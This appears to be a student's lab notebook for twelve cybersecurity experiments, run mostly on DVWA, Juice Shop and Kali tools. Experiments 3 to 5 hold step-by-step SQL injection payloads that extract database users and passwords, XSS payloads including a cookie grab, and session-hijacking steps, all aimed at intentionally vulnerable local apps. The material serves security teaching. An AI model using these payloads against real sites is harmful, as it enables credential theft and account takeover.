@@ -1,0 +1,501 @@
+Expmt 1
+
+Part 1: Password checking
+
+password.py
+
+import re
+def check_password_strength(password):
+    if len(password) < 8:
+        return "Weak: Password must be at least 8 characters long."
+    if not any(char.isdigit() for char in password):
+        return "Weak: Password must include at least one number."
+    if not any(char.isupper() for char in password):
+        return "Weak: Password must include at least one uppercase letter."
+    if not any(char.islower() for char in password):
+        return "Weak: Password must include at least one lowercase letter."
+    if not re.search(r'[!@#$%^&*(),.?":{}|<>]', password):
+        return "Medium: Add special characters to make your password stronger."
+    return "Strong: Your password is secure!"
+
+def password_checker():
+    print("Welcome to the Password Strength Checker!")
+    while True:
+        password = input("\nEnter your password (or type 'exit' to quit): ")
+        if password.lower() == "exit":
+            print("Thank you for using the Password Strength Checker! Goodbye!")
+            break
+        result = check_password_strength(password)
+        print(result)
+
+if __name__ == "__main__":
+    password_checker()
+
+
+Part 2: Phishing
+
+Open any email -> 3 dots -> show original -> download original
+Open EML analyzer, upload downloaded email, copy IP address in headers
+Open Virustotal, enter the copied IP
+
+
+
+
+-----------------------------------------------------------------------------------
+
+
+
+Expmt 2
+
+Packet Sniffing and Network Traffic Analysis with Wireshark 
+
+open kali Linux
+Terminal 1: python3 -m http.server 8080
+Terminal 2: sudo tcpdump -i any -w capture.pcap port 8080
+Open http://localhost:8080 , refresh few times
+Go back to terminal 2 and do ctrl+c
+Open FileManager -> Click on capture.pcap file
+Wireshark will be opened
+Search for http OR http.request.method == "POST" and click on any http packet
+It will show data in binary format
+
+
+----------------------------------------------------------------------------------
+
+
+Expmt 3
+
+SQL Injection Attack on Test Application (DVWA/WebGoat) 
+
+Opening DVWA in kali Linux:
+
+sudo apt update
+sudo apt install dvwa –y (if not installed)
+sudo service apache2 start
+sudo service mysql start
+sudo nano /etc/dvwa/config.inc.php
+Ensure:
+$_DVWA['db_password'] = '';
+Firefox -> http://127.0.0.1/dvwa
+Login:
+o Username: admin
+o Password: password
+
+
+OR
+
+Open docker desktop in windows
+Open cmd, run docker run --rm -it -p 80:80 vulnerables/web-dvwa
+open chrome and search localhost
+login to dvwa website with admin and password
+create/reset database
+Relogin
+security=low
+Choose SQL injection and give commands
+1 (display user details) 
+1' OR '1'='1 (auth bypass)
+1' ORDER BY 1-- - 
+1' ORDER BY 2-- - 
+1' ORDER BY 3-- - (no. of cols)
+1' UNION SELECT 1,2-- - (union based inj)
+1' UNION SELECT database(),2-- - (to get db name)
+1' UNION SELECT table_name,2 
+FROM information_schema.tables 
+WHERE table_schema=database()-- - (extract table names)
+1' UNION SELECT column_name,2 
+FROM information_schema.columns  
+WHERE table_name='users'-- - (extract col names)
+1' UNION SELECT user,password FROM users-- - (extract username and pass)
+
+
+-----------------------------------------------------------------------------------
+
+
+Expmt 4
+
+Finding and Exploiting XSS Vulnerabilities 
+
+open dvwa
+create/reset db and security=low
+
+1.Reflected XSS
+<script>alert('XSS')</script> 
+output: Hello, pop up(in kali linux)
+______________
+2.Stored XSS
+Name: <h1>Hacked</h1> 
+Message: <script>alert('Stored XSS')</script> 
+output: hello, pop up
+_______________
+3.DOM XSS
+In the URL bar add: #<script>alert('DOM XSS')</script> 
+enter then output: popup
+______________
+4.Capture Cookie (Lab Demo) 
+In Stored XSS Message box: 
+<script>alert(document.cookie)</script> 
+output: popup with cookieId
+
+
+-------------------------------------------------------------------------------------
+
+Expmt 5
+
+Testing Authentication Weaknesses and Session Management 
+
+Part 1 : Weak Password Authentication
+
+DVWA -> Vulnerabilities -> Brute Force
+Try common passwords for username : admin
+pw: admin, 123456, password(logged in)
+
+_____________________
+
+Part 2 : Session Management Vulnerabilities
+
+Login to DVWA
+Right Click → Inspect → Storage → Cookies
+PHPSESSID is visible
+
+_____________
+
+Part 3 : Session Hijacking
+
+Open DVWA 
+DVWA security level = LOW 
+Log in
+Right Click → Inspect → Storage → Cookies
+Copy the Session ID (PHPSESSID)
+Open DVWA in private window
+Right Click → Inspect → Storage → Cookies
+replace the PHPSESSID with copied value -> Enter
+Refresh Page or change login.php to index.php
+You are logged in
+
+____________________
+
+Part 4 : Session Fixation
+
+Open DVWA 
+DVWA security level = LOW 
+Note the Session ID (Before Login)
+Login WITHOUT Closing Browser, Do NOT refresh, do NOT close browser
+Check Session ID AGAIN (After Login)
+Both are same
+
+DVWA security level = HIGH or Impossible
+Note the Session ID (Before Login)
+Login WITHOUT Closing Browser, Do NOT refresh, do NOT close browser
+Check Session ID AGAIN (After Login)
+Both are different
+
+-----------------------------------------------------------------------------------
+
+Expmt 6
+
+Analyzing Android App Permissions and Mobile Traffic 
+
+-Android studio -> more actions -> virtual device manager
+- click + then choose Pixel 2 ->api 33 , services: google apis -> finish
+- After downloading, click on play button, wait for emulator to open
+
+If not opening:
+cd C:\Users\Admin\AppData\Local\Android\Sdk\emulator 
+emulator -list-avds 
+emulator -avd Pixel_9 -http-proxy http://10.0.2.2:8080 
+
+- In emulator : Settings -> Network & Internet -> Internet -> Click connected wifi -> edit -> advanced options -> Proxy → Manual
+Hostname → 10.0.2.2
+Port → 8081 -> Save
+
+-Outside: Open burp suite -> Burp → Proxy → Proxy settings → Proxy Listeners → Select existing listener (usually 127.0.0.1:8080) -> Edit → Bind to → All interfaces → Port → 8081 (or 8080 if free) → OK
+
+Burp → Proxy → Intercept → Intercept ON
+
+Emulator → Chrome
+→ type → http://neverssl.com
+
+Burp → Proxy → HTTP history
+→ Requests visible ✔
+
+If not visible:
+Turn off intercept,
+cmd: cd C:\Users\tnksi\AppData\Local\Android\Sdk\platform-tools
+adb devices ,
+adb shell settings put global http_proxy 10.0.2.2:8080 ,
+adb shell settings get global http_proxy , search again
+
+-Burp suite -> proxy settings -> search import/export ca certificate -> select certificate in der format -> browse and choose downloads -> name = burpcer.der -> create
+
+-Open cmd , 
+cd C:\Users\tnksi\AppData\Local\Android\Sdk\platform-tools
+adb push C:\Users\tnksi\Downloads\burpcer.der /sdcard/Download/
+
+-Inside emulator: settings -> security -> more security -> Encryption & credentials -> Install a certificate -> CA cert -> Install anyway -> in downloads choose burpcer.der
+
+Emulator → Chrome
+→ type → https://example.com
+
+Burp → HTTP history
+→ HTTPS visible ✔
+
+
+------------------------------------------------------------------------------------------------
+
+Expmt 7
+
+Testing IoT Device Security (default passwords, open ports) 
+
+-Open docker desktop
+-open cmd -> docker run -d -p 8090:3000 --name juiceshop bkimminich/juice-shop
+-localhost:8090 in chrome
+-ipconfig in cmd and copy ipv4 address
+-open kali Linux terminal
+nmap localhost
+nmap -sV 192.168.0.148
+-in chrome logout and login into juiceshop
+admin@juice-sh.op    admin123
+jim@juice-sh.op      ncc-1701
+-right click -> inspect -> network -> refresh -> apply fetch/xhr filter -> plaintext requests are seen
+
+
+-------------------------------------------------------------------------------------------------------
+
+Expmt 8
+
+Creating and Analyzing Disk Images with FTK Imager 
+
+rm -f practice_disk.dd disk_image.dd acquisition.log (only if these files already exist)
+
+dd if=/dev/zero of=practice_disk.dd bs=1M count=100
+
+mkfs.ext4 practice_disk.dd
+
+sudo mkdir -p /mnt/practice
+
+sudo mount -o loop practice_disk.dd /mnt/practice
+
+echo "Cybersecurity Lab Evidence" | sudo tee /mnt/practice/evidence.txt
+
+ls /mnt/practice
+
+dc3dd if=practice_disk.dd of=disk_image.dd hash=md5 log=acquisition.log
+
+ls
+
+sudo autopsy
+
+-open http://localhost:9999/autopsy
+
+-new case -> name = CyberForensicLab -> give description and add a name(sindhu)
+
+- Add host name= KaliLabMachine and give description 
+-Add image -> /home/kali/disk_image.dd , select partition , symlink
+-choose calculate hash value , verify hash -> add
+
+-Click analyse ->keyword search -> type "evidence" , choose ascii Unicode
+-click on blue colour ascii
+
+
+--------------------------------------------------------------------------------------------
+
+Expmt 9
+
+Log File Analysis for Incident Detection
+
+
+open terminal in kali Linux
+
+-navigate to log dir
+cd /var/log
+ls
+sudo less /var/log/dpkg.log , press q to exit
+
+-capture login history
+last
+
+-System Logs using journalctl
+-logs output
+journalctl | less
+
+-Failed SSH Attempts
+journalctl | grep "Failed"
+
+-SSH Login Activity
+journalctl | grep ssh
+
+-Error Detection
+journalctl | grep -i error
+
+-Apache Log Analysis
+cd /var/log/apache2 
+ls
+sudo less access.log
+
+-Suspicious Requests
+-failed web requests (404 errors)
+grep "404" /var/log/apache2/access.log
+
+-Package Activity
+less /var/log/dpkg.log
+
+-Real-Time Monitoring
+sudo journalctl -f
+
+-SIMULATE FAILED SSH LOGIN
+sudo apt install openssh-server -y
+sudo service ssh start
+ip a
+ssh fakeuser@localhost
+ssh kali@localhost
+
+-Check Failed Logins
+journalctl | grep "Failed password"
+
+-Extract Suspicious IP
+journalctl | grep "Failed password" | awk '{print $11}'
+
+-Count Attempts Per IP
+journalctl | grep "Failed password" | awk '{print $11}' | sort | uniq -c | sort -nr
+
+sudo lastb
+
+journalctl --since "10 minutes ago"
+
+
+------------------------------------------------------------------------------------------
+
+Expmt 10
+
+Network Forensics with Wireshark (Analyzing captured attack traffic) 
+
+-open kali Linux terminal and type
+wireshark &
+-wireshark will open
+-select eth0
+-in filter type and apply:
+tcp
+ip.addr == 192.168.0.161 → filters packets of a specific IP
+ip.src== 192.168.0.161
+-Right click on any TCP packet->Follow->TCP Stream
+-Open terminal and type 
+nmap –sS 192.168.0.156 (windows ip)
+-In wireshark, go to Statistics and choose:
+Capture File Properties
+Resolved Address
+Protocol Hierarchy Statistics
+Conversations
+Packet Length
+End Points
+Statistics-> I/O Graphs
+
+
+--------------------------------------------------------------------------------------
+
+Expmt 11
+
+Privacy Audit of Popular Apps/Websites and Data Breach Case Study Analysis 
+
+->In Kali linux ->terminal
+ sudo apt update
+ sudo apt install nodejs npm –y
+->Install nativefier
+ sudo npm install -g nativefier
+
+Part 1) WhatsApp
+in terminal:
+ nativefier https://web.whatsapp.com
+->folder is created ->web-whatsapp-linux-x64
+  cd that path -> cd WhatsAppWeb-linux-x64 (./WhatsAppWeb if url doesn't open)
+
+open url ->Login through whatsapp scan using mobile
+->Open firefox and go to - 
+   https://reports.exodus-privacy.eu.org 
+->Search for WhatsApp ->choose whtsp web -> Number of trackers, Permissions used
+
+->Start Wireshark -> Select interface (eth0 / wlan0) ->Click Start Capture
+->Generate Traffic -> in whatsapp web send messages, images
+->Apply filters->use - tls, dns
+
+**********************************************************************
+
+Part 2) Facebook
+
+->Start burp suite -> check proxy listeners 127.0.0.1 8080 - all interfaces
+in firefox -> settings -> network settings -> manual proxy config
+http proxy - 127.0.0.1, port = 8080
+
+- in burpsuite turn on intercept and see traffic
+
+in browser type http://burpsuite and download CA certificate
+Go to firefox -> Settings -> privacy & security -> Certificates -> View -> Import -> Choose downloaded certificate
+Then select Trust this CA to identify websites and add
+
+Open facebook and login
+
+in firefox -> settings -> network settings -> manual proxy config
+Choose Also use this proxy for HTTPS
+
+You can see https://facebook traffic in burp
+
+-in browser right click -> inspect -> network
+
+ https://haveibeenpwned.com 
+Enter email → check breach status
+
+-------------------------------------------------------------------------------------------
+
+Expmt 12
+
+Conducting a Security Audit and Risk Assessment
+
+
+1 System info
+windows+R -> msinfo32
+
+2: Check Windows Updates
+Open Settings -> Windows Update -> Click Check for updates
+
+3: Check Firewall Status
+Search: Windows Defender Firewall
+Click Turn Windows Defender Firewall on or off
+
+4 Check Antivirus (Windows Security)
+Open Windows Security
+Go to Virus & Threat Protection
+Real-time protection → ON
+Last scan → Recent
+
+5: Check Password & Account Security
+Settings → Accounts → Sign-in options
+Password / PIN enabled
+Windows Hello (optional)
+
+6: Check Installed Applications
+Settings → Apps → Installed apps
+Look for:
+Unknown software
+Cracked tools
+
+7: Check Startup Programs
+Press Ctrl + Shift + Esc
+Go to Startup tab
+Disable: Unknown apps
+
+8: Check Network Security
+Settings → Network & Internet
+Check:
+WiFi connection
+Network type → Private/Public
+
+9: Check Browser Security
+Steps (Chrome/Edge):
+Go to Settings → Privacy & Security
+Check:
+Safe browsing ON
+Remove unknown extensions
+
+10: Check Data Backup
+Search: Backup settings
+Check:
+OneDrive / External backup
